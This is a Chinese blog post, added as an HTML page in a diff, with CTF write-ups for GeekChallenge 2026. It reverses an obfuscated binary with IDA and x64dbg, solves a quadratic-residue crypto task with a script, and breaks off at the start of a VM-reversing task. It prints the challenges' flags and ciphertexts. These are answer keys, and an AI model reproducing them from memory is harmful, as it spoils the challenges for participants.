@@ -1,0 +1,1188 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>极客大挑战 2026部分题WriteUp | 听风鸣事</title><meta name="author" content="fryy13427"><meta name="copyright" content="fryy13427"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="本文关于极客大挑战 2026（SYC GeekChallenge 2026）部分题目的解题过程。">
+<meta property="og:type" content="article">
+<meta property="og:title" content="极客大挑战 2026部分题WriteUp">
+<meta property="og:url" content="https://fryy13427.github.io/2026/11/29/jike-2026-writeup/index.html">
+<meta property="og:site_name" content="听风鸣事">
+<meta property="og:description" content="本文关于极客大挑战 2026（SYC GeekChallenge 2026）部分题目的解题过程。">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://fryy13427.github.io/img/avatar.png">
+<meta property="article:published_time" content="2026-11-29T04:00:00.000Z">
+<meta property="article:modified_time" content="2026-11-29T08:47:27.769Z">
+<meta property="article:author" content="fryy13427">
+<meta property="article:tag" content="逆向">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="Web">
+<meta property="article:tag" content="WriteUp">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://fryy13427.github.io/img/avatar.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "极客大挑战 2026部分题WriteUp",
+  "url": "https://fryy13427.github.io/2026/11/29/jike-2026-writeup/",
+  "image": "https://fryy13427.github.io/img/avatar.png",
+  "datePublished": "2026-11-29T04:00:00.000Z",
+  "dateModified": "2026-11-29T08:47:27.769Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "fryy13427",
+      "url": "https://fryy13427.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.ico"><link rel="canonical" href="https://fryy13427.github.io/2026/11/29/jike-2026-writeup/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '极客大挑战 2026部分题WriteUp',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/irena-mascot.css"><meta name="generator" content="Hexo 7.3.0"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/avatar.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">6</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">17</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">3</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/banner.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">听风鸣事</span></a><a class="nav-page-title" href="/"><span class="site-name">极客大挑战 2026部分题WriteUp</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">极客大挑战 2026部分题WriteUp</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-29T04:00:00.000Z" title="发表于 2026-11-29 12:00:00">2026-11-29</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-11-29T08:47:27.769Z" title="更新于 2026-11-29 16:47:27">2026-11-29</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/">CTF</a><i class="fas fa-angle-right post-meta-separator"></i><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/%E6%AF%94%E8%B5%9B/">比赛</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">13.6k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>59分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><p>本文关于极客大挑战 2026（SYC GeekChallenge 2026）部分题目的解题过程。</p>
+<span id="more"></span>
+
+<h2 id="逆向"><a href="#逆向" class="headerlink" title="逆向"></a>逆向</h2><h3 id="needy-streamer"><a href="#needy-streamer" class="headerlink" title="needy_streamer"></a>needy_streamer</h3><p>这是一道逆向题，我们下好后就是exe程序，我们放在die里面查看得到</p>
+<p><img src="/images/jike-wp-01.png"></p>
+<p>黑盒运行得到</p>
+<p><img src="/images/jike-wp-02.png"></p>
+<p>我们放在ida里面先去找一下黑盒运行里面的字符串</p>
+<p><img src="/images/jike-wp-03.png"></p>
+<p>我们找到在黑盒运行运行的字符串，The archive rejects this ending.</p>
+<p>Ida还给了我们交叉引用的地址：main:loc_14000198C。另外一句</p>
+<p>ENDING UNLOCKED: Do You Love Me?地址为main:loc_140001BF8</p>
+<p>回到main看到伪代码。这是一段加了很多控制流混淆的伪代码，</p>
+<p><img src="/images/jike-wp-04.png"></p>
+<p>如图这段代码中只有打印，和读取数据是真代码，while ( dword_140024608 &gt;&#x3D; 10 &amp;&amp; ((n-1)*n &amp; 1) !&#x3D; 0 )是恒假循环，永不执行，代码中还有很多这样的.我们需要找的是校验相关的代码，我们去找memcmp，跳到跳到真正的校验那几行。（main 里的恒假谓词地址是 dword_140024608；sub_140002710 内部对应的是 dword_140024600，二者是不同函数各自的混淆标志。）</p>
+<p><img src="/images/jike-wp-05.png"></p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">case 19169:</span><br><span class="line">    sub_140002710(Buf1, 44);                    // ① 对输入做变换</span><br><span class="line">    v18 = memcmp(Buf1, &amp;unk_140019350, 0x2Cu);  // ② 和 44 字节常量比较 ← 判卷处</span><br><span class="line">    v19 = 11478;</span><br><span class="line">    if ( !v18 )                                 // 相等 → 成功</span><br><span class="line">      v19 = 15724;</span><br><span class="line">    *v59 = v19;</span><br></pre></td></tr></table></figure>
+
+<p>main 伪代码里还有一行长度门：strlen(Buf1) &#x3D;&#x3D; 44 才进入变换与 memcmp——长度不对的候选 flag 连变换都不会进、直接被拒。</p>
+<p>我们需要看memcmp校验之前sub_140002710做的变换，点进去看，进去之后我们发现还是一段经过重度混淆的伪代码，我们要找到真正运行的函数。这段代码进去之后大部分都是无意义的代码。这里我把真正运行的逻辑找出来。</p>
+<p><img src="/images/jike-wp-06.png"></p>
+<p>这里就是RC4的初始化过程给 256 个格子的 S 表填初始值</p>
+<p><img src="/images/jike-wp-07.png"></p>
+<p>这是函数运算中密钥使用的阶段（KSA第一次）</p>
+<p><img src="/images/jike-wp-08.png"></p>
+<p>这就是swap 交换 S [i] 和 S [j] + i++</p>
+<p><img src="/images/jike-wp-09.png"></p>
+<p>这里用搅好的表逐字节改你的输入</p>
+<p><img src="/images/jike-wp-10.png"></p>
+<p><img src="/images/jike-wp-11.png"></p>
+<ul>
+<li>LABEL_106 &#x2F; LABEL_110 位于恒假谓词（dword_140024600 &gt;&#x3D; 10 &amp;&amp; …）保护之下，是永不触发的死代码，不参与实际变换；真正逐字节改输入的是图 9 中带 *(_BYTE *)(*v56 + *v57) +&#x3D; … 的循环。</li>
+</ul>
+<p>那这个函数sub_140002710其实做了：</p>
+<p>把你输入的 44 个字符搅成另外 44 个字节，让 main 拿去和暗号 unk_140019350 比对。</p>
+<p>现在我们需要密钥常量 aPChanLiveLoveS，伪代码 642 行 aPChanLiveLoveS[i &amp; 0xF] 用它搅拌 S 表 ——&amp; 0xF &#x3D; 取后 4 位 &#x3D; 0~15和密文常量 unk_140019350，main 的逻辑是：你输入的 44 个字符 → sub_140002710 加密变换 → 结果和它 memcmp 比较。</p>
+<p>我们找到 aPChanLiveLoveS</p>
+<p><img src="/images/jike-wp-12.png"></p>
+<p>密钥为：50 2d 63 68 61 6e 5f 6c 69 76 65 5f 6c 6f 76 65 &#x3D; P-chan_live_love</p>
+<p>注：IDA 伪代码里的显示名为 aPChanLiveLoveS，实际 16 字节是 50 2d 63 68 61 6e 5f 6c 69 76 65 5f 6c 6f 76 65 &#x3D; P-chan_live_love。</p>
+<p>在unk_140019350可以找到密文</p>
+<p><img src="/images/jike-wp-13.png"></p>
+<p>密文为：</p>
+<p>8b 0d 1f ca 31 d0 4e f4 9e 11 28 fa 95 58 fa 17 05 25 51 62 82 fb c0 25 b7 ab bf e6 b5 40 67 98 e6 66 42 4f 97 12 01 87 88 35 db 6a</p>
+<p>我得到密文和密钥尝试标准 RC4 + 96 种变体（4 种 j 公式 × 256&#x2F;768 轮 × 2 种 PRGA × 3 种混合下标 × XOR &#x2F; 加减法）解密但没有成功。那就用 x64dbg 动态调试：断点下在 bp needy_streamer.exe+17710 上面。因为 main 函数 243 行（下面的 case 19169）就是校验处：</p>
+<p>case 19169:</p>
+<p>sub_140002710(Buf1, 44);                    &#x2F;&#x2F; ① 把输入就地变换</p>
+<p>v18 &#x3D; memcmp(Buf1, &amp;unk_140019350, 0x2Cu);  &#x2F;&#x2F; ② 变换后的 44 字节 vs 密文</p>
+<p>断在这里，等于停在变换刚做完、还没比较的那一瞬间。</p>
+<p>这里不能直接 bp memcmp：该 exe 的导入表只有 KERNEL32.dll，memcmp 是静态链接进 .text 的内部实现（RVA 0x17710）。用「模块名+偏移」写法（不受 ASLR 影响）：</p>
+<p>bp needy_streamer.exe+17710</p>
+<p>断下后：RCX&#x3D;Buf1（变换后的 44 字节）、RDX&#x3D;密文地址（内存开头应为 8B 0D 1F CA…）、R8&#x3D;0x2C（memcmp 第三个参数&#x3D;比较长度，Windows x64 约定依次为 RCX&#x2F;RDX&#x2F;R8&#x2F;R9）。R8&#x3D;&#x3D;2C 才说明这是 main 的校验调用，否则是 CRT 的其他 memcmp 调用，F9 放行。</p>
+<p><img src="/images/jike-wp-14.png"></p>
+<ul>
+<li><p>这里我们可以把RDX 和 RCX放在内存窗口看一下：看内存窗口：RDX开头应该是 8B 0D 1F CA 31 D0 4E F4 …——这是密文，说明断点没断错。</p>
+</li>
+<li><p>在 x64dbg 命令栏执行 savedata “C:\Users\tingfeng\Desktop\outA.bin”, rcx, 44。注意 x64dbg 默认按十六进制解析数字，44 实际是 0x44&#x3D;68 字节，所以 outA.bin 是 68 字节——前 44 字节就是有效数据，脚本里用 [:44] 截取。B 组改用 0x2C 保存，正好 44 字节。</p>
+</li>
+<li><p>这里我们就是用差分法在求值。</p>
+</li>
+<li><p>这个变换对每个字节其实是“加上一个只与密钥和内部状态有关的偏移”：out[k] &#x3D; (input[k] + d[k]) mod 256，其中 d[k] 与输入内容无关。</p>
+</li>
+<li><p>输入 44 个 A：out_A[k] &#x3D; 0x41 + d[k]，所以 d[k] &#x3D; out_A[k] − 0x41；再用 44 个 B 做对照：若 out_B[k] − out_A[k] 全为 1，就实测验证了 d[k] 与输入无关。校验要求 out[k] &#x3D;&#x3D; ct[k]，所以 flag[k] &#x3D; (ct[k] − d[k]) mod 256。全程不需要完全还原变换内部公式，用测量代替推导。</p>
+</li>
+<li><p>我们得到A和B的数据之后运行脚本就可以算出flag。脚本内容如下：</p>
+</li>
+<li><h1 id="coding-utf-8"><a href="#coding-utf-8" class="headerlink" title="-*- coding: utf-8 -*-"></a>-*- coding: utf-8 -*-</h1></li>
+<li><p>ct &#x3D; bytes.fromhex(“8b0d1fca31d04ef49e1128fa9558fa170525516282fbc025b7abbfe6b5406798e666424f971201878835db6a”)</p>
+</li>
+<li><p>outA &#x3D; open(r”C:\Users\tingfeng\Desktop\outA.bin”, “rb”).read()[:44]</p>
+</li>
+<li><p>outB &#x3D; open(r”C:\Users\tingfeng\Desktop\outB.bin”, “rb”).read()[:44]</p>
+</li>
+<li><p>print(“outA len:”, len(outA), “outB len:”, len(outB))</p>
+</li>
+<li><p>print(“outA hex:”, outA.hex())</p>
+</li>
+<li><p>print(“outB hex:”, outB.hex())</p>
+</li>
+<li><p>diff &#x3D; [(b - a) &amp; 0xFF for a, b in zip(outA, outB)]</p>
+</li>
+<li><p>print(“diff:”, diff)</p>
+</li>
+<li><p>print(“diff all 1:”, all(x &#x3D;&#x3D; 1 for x in diff))</p>
+</li>
+<li><p>d    &#x3D; [(o - 0x41) &amp; 0xFF for o in outA]</p>
+</li>
+<li><p>flag &#x3D; bytes((c - dd) &amp; 0xFF for c, dd in zip(ct, d))</p>
+</li>
+<li><p>print(“flag len:”, len(flag))</p>
+</li>
+<li><p>print(“flag repr:”, repr(flag))</p>
+</li>
+</ul>
+<p><img src="/images/jike-wp-15.png"></p>
+<ul>
+<li><p>得到最终的flag为：</p>
+</li>
+<li><p><strong><code>syc&#123;4hen_y0u_g3t_th0_l4st_ending_but_real1?&#125;</code></strong></p>
+</li>
+<li><p>把算出的 flag 重新输入 needy_streamer.exe，程序显示 ENDING UNLOCKED: Do You Love Me?，校验通过，本题完成。</p>
+</li>
+</ul>
+<p><img src="/images/jike-wp-16.png"></p>
+<h3 id="Quadratic-Shadow"><a href="#Quadratic-Shadow" class="headerlink" title="Quadratic Shadow"></a>Quadratic Shadow</h3><p>本题是密码学的一道入门题目我们下载好文件之后在pycharm64中打开。如下：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><span class="line">from sage.all import ZZ, is_prime</span><br><span class="line">from hashlib import sha256</span><br><span class="line"></span><br><span class="line">flag = b&quot;?&quot;</span><br><span class="line">m = bytes(flag)</span><br><span class="line"></span><br><span class="line">p = 115792089237316195423570985008687907853269984665640564039457584007913129639319</span><br><span class="line"></span><br><span class="line">x = ZZ(int.from_bytes(</span><br><span class="line">    sha256(b&quot;quadratic-shadow-secret&quot;).digest(),</span><br><span class="line">    &quot;big&quot;</span><br><span class="line">) % (p - 1) + 1)</span><br><span class="line"></span><br><span class="line">c = (x * x) % p</span><br><span class="line"></span><br><span class="line">key = sha256(str(x).encode()).digest()</span><br><span class="line">ct = bytes(</span><br><span class="line">    m[i] ^ key[i % len(key)]</span><br><span class="line">    for i in range(len(m))</span><br><span class="line">)</span><br><span class="line"></span><br><span class="line">print(&quot;p =&quot;, p)</span><br><span class="line">print(&quot;c =&quot;, c)</span><br><span class="line">print(&quot;ct =&quot;, ct.hex())</span><br><span class="line"></span><br><span class="line">assert is_prime(p)</span><br><span class="line">assert p % 4 == 3</span><br><span class="line">assert pow(int(x), 2, int(p)) == int(c)</span><br><span class="line"></span><br><span class="line">#data</span><br><span class="line">&quot;&quot;&quot;p = 115792089237316195423570985008687907853269984665640564039457584007913129639319</span><br><span class="line">c = 115099552378053773561600805027724127595796638481650476626999444767493861143197</span><br><span class="line">ct = a37cc37e731f166ebcfaf0e005858cb90c443de1cdc5c22ea390adc358dedc96c07ac56471130a&quot;&quot;&quot;</span><br></pre></td></tr></table></figure>
+
+<p>这道题全部的flag算法都在代码中我们逐条解析一下：</p>
+<p>导入</p>
+<p>SageMath（简称 Sage）是一个数学计算环境，从这里导入两个东西：ZZ：整数环（Integers）和is_prime：素数判断函数。</p>
+<p>hashlib 是 Python 标准库，sha256 是一个哈希函数</p>
+<p>存放flag：</p>
+<p>flag &#x3D; b”?”这里 b”?” 只是占位符，运算时将b”?”换为真正的flag，</p>
+<p>bytes(flag) 把 flag 转成 bytes</p>
+<p>模数 p：</p>
+<p>它是整道题所有取模运算的模数。特意选成素数且满足 p % 4 &#x3D;&#x3D; 3—— 这两个性质在最后的断言里会被保证，也是解题的钥匙。</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">x = ZZ(int.from_bytes(</span><br><span class="line">    sha256(b&quot;quadratic-shadow-secret&quot;).digest(),</span><br><span class="line">    &quot;big&quot;</span><br><span class="line">) % (p - 1) + 1)</span><br></pre></td></tr></table></figure>
+
+<p>生成秘密X：</p>
+<ul>
+<li><p>sha256(b”quadratic-shadow-secret”).digest()：对写死的字符串算 sha256，得到 32 字节摘要；</p>
+</li>
+<li><p>int.from_bytes(…, “big”)：把这 32 字节按大端拼成一个整数（范围 0 ~ 2²⁵⁶−1）；</p>
+</li>
+<li><p>% (p - 1)：取余 → 范围 [0, p−2]；</p>
+</li>
+<li><ul>
+<li>1：范围变成 [1, p−1]。加 1 是为了保证 x ≠ 0（x&#x3D;0 时 c&#x3D;0，题就废了）；</li>
+</ul>
+</li>
+<li><p>ZZ(…)：包成 Sage 整数，数学上没变化</p>
+</li>
+</ul>
+<p>输入是写死的公开常量，没有任何随机数 → x 是确定性生成的</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">c = (x * x) % p（将x放进c中）</span><br></pre></td></tr></table></figure>
+
+<p>先算 x×x 再对 p 取余，这就是本题的加密算法。</p>
+<p>key &#x3D; sha256(str(x).encode()).digest()   （从 x 生成对称密钥）</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">ct = bytes(</span><br><span class="line">    m[i] ^ key[i % len(key)]</span><br><span class="line">for i in range(len(m))</span><br></pre></td></tr></table></figure>
+
+<p>）        （加密 flag（逐字节异或））</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">print(&quot;p =&quot;, p)</span><br><span class="line">print(&quot;c =&quot;, c)</span><br><span class="line">print(&quot;ct =&quot;, ct.hex())</span><br></pre></td></tr></table></figure>
+
+<p>（输出题目给的三个量，data 里的数据：p、c、ct 全公开，未知的只有 x（和 flag））</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">assert is_prime(p)                # p 必须是素数</span><br><span class="line">assert p % 4 == 3                 # p 除以 4 余 3</span><br><span class="line">assert pow(int(x), 2, int(p)) == int(c)   # 自检 c = x² mod p</span><br></pre></td></tr></table></figure>
+
+<p>这就是本题的加密逻辑：加密流程 → p≡3 mod 4 模平方根公式 → 双根枚举 → 异或解密 → sha256 派生验证</p>
+<p>知道后我们用脚本解密：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"># solve_quadratic_shadow_secret.py</span><br><span class="line"># 破解思路：p ≡ 3 (mod 4) 时，模平方根可直接用公式 x = c^((p+1)/4) mod p 求出，</span><br><span class="line"># 从而还原 key = sha256(str(x))，再对 ct 逐字节异或得到 flag。</span><br><span class="line">from hashlib import sha256</span><br><span class="line"></span><br><span class="line">p = 115792089237316195423570985008687907853269984665640564039457584007913129639319</span><br><span class="line">c = 115099552378053773561600805027724127595796638481650476626999444767493861143197</span><br><span class="line">ct = bytes.fromhex(&quot;a37cc37e731f166ebcfaf0e005858cb90c443de1cdc5c22ea390adc358dedc96c07ac56471130a&quot;)</span><br><span class="line"></span><br><span class="line"># 1) 直接从源码还原“真实”的 x，用于验证恢复结果是否正确</span><br><span class="line">x_true = int.from_bytes(sha256(b&quot;quadratic-shadow-secret&quot;).digest(), &quot;big&quot;) % (p - 1) + 1</span><br><span class="line">print(&quot;[验证] 由 sha256 派生的真实 x   :&quot;, x_true)</span><br><span class="line">print(&quot;[验证] x_true^2 mod p == c ?    :&quot;, pow(x_true, 2, p) == c)</span><br><span class="line"></span><br><span class="line"># 2) 不知道 sha256 原文也能恢复 x：</span><br><span class="line">#    p ≡ 3 (mod 4) 时，c 的模平方根 = c^((p+1)/4) (mod p)</span><br><span class="line">x1 = pow(c, (p + 1) // 4, p)   # 一个平方根</span><br><span class="line">x2 = p - x1                     # 另一个平方根（因为 (p-x)^2 ≡ x^2 (mod p)）</span><br><span class="line"></span><br><span class="line">for label, x in [(&quot;x1&quot;, x1), (&quot;x2&quot;, x2)]:</span><br><span class="line">    match = &quot;一致&quot; if x == x_true else &quot;不一致&quot;</span><br><span class="line">    key = sha256(str(x).encode()).digest()</span><br><span class="line">    msg = bytes(ct[i] ^ key[i % len(key)] for i in range(len(ct)))</span><br><span class="line">    print(f&quot;&#123;label&#125; = &#123;x&#125;  (&#123;match&#125;)&quot;)</span><br><span class="line">print(f&quot;解密结果: &#123;msg!r&#125;&quot;)</span><br><span class="line">得到flag为：SYC&#123;quadratic_residue_Cryp0_1s_S0_Easy&#125;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h3 id="sword-vm"><a href="#sword-vm" class="headerlink" title="sword_vm"></a>sword_vm</h3><p>这是一道Vm的逆向题目，我们下载好文件后看到的就是exe文件，我们黑盒运行看看情况：</p>
+<p><img src="/images/jike-wp-17.png"></p>
+<p>没有给出多少信息我们放在ida里面去看</p>
+<p><img src="/images/jike-wp-18.png"></p>
+<p>观察ida给我们的伪代，这里就是主函数的位置。往下看到有3个do while的结构，这是打开始打印故事的程序不用管，往下看可以得到</p>
+<p><img src="/images/jike-wp-19.png"></p>
+<p>67行代码就是在检验我们的输入，对应黑盒运行的情况，这里还知道校验长度为9，检验要调用函数sub_140001270，追进去看看。</p>
+<p><img src="/images/jike-wp-20.png"></p>
+<p>这里我们就可以验证了题目说的VM虚拟机。</p>
+<p><img src="/images/jike-wp-21.png"></p>
+<p>这里我们可以看到74行和92行都是从byte_140012320读取的字节，它是 307 字节加密字节码的唯一来源，所以我们去看看。</p>
+<p><img src="/images/jike-wp-22.png"></p>
+<p>byte_140012320这里面又328个字节，0 ~ 306（0x133）307 字节加密的 VM 字节码密文，312 ~ 320（0x138 起）9 字节0x5A 指令里做自校验的对照常量。我们拿到运算的数据之后回到sub_140001270,看到</p>
+<p><img src="/images/jike-wp-23.png"></p>
+<p>这就是加密过程。到这我们用脚本解开字节：</p>
